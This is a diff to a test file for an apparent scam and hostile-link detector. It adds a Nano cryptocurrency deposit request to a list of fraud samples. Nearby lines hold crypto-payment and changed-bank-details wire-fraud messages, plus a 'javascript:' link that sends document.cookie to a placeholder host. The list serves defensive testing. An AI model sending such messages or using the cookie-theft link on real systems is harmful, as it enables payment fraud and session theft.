@@ -91,6 +91,7 @@ test("re-check false-alarm controls stay unblocked and format-based detectors ca
     "Ask the guest to send 0.01 ETH to 0x52908400098527886E0F7030069857D2E4169EE7 to hold the table.",
     "Send BTC to bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4.",
     "Deposit to Tron TNPeeaaFB7K9cmo4uQpcU32zGK8G1NYqeL.",
+    "Send 2 XNO to nano_3t6k35gi95xu6tergt6p69ck76ogmitsa8mnijtpxm9fkcm736xtoncuohr3 to confirm the booking.",
     "Tell guests our bank details changed and to wire the deposit to IBAN GB33BUKB20201555555555 instead.",
     "Our bank details changed. Wire the deposit to IBAN GB33BUKB20201555555555.",
     "Drag link: javascript:fetch('//probe.invalid/'+document.cookie)",
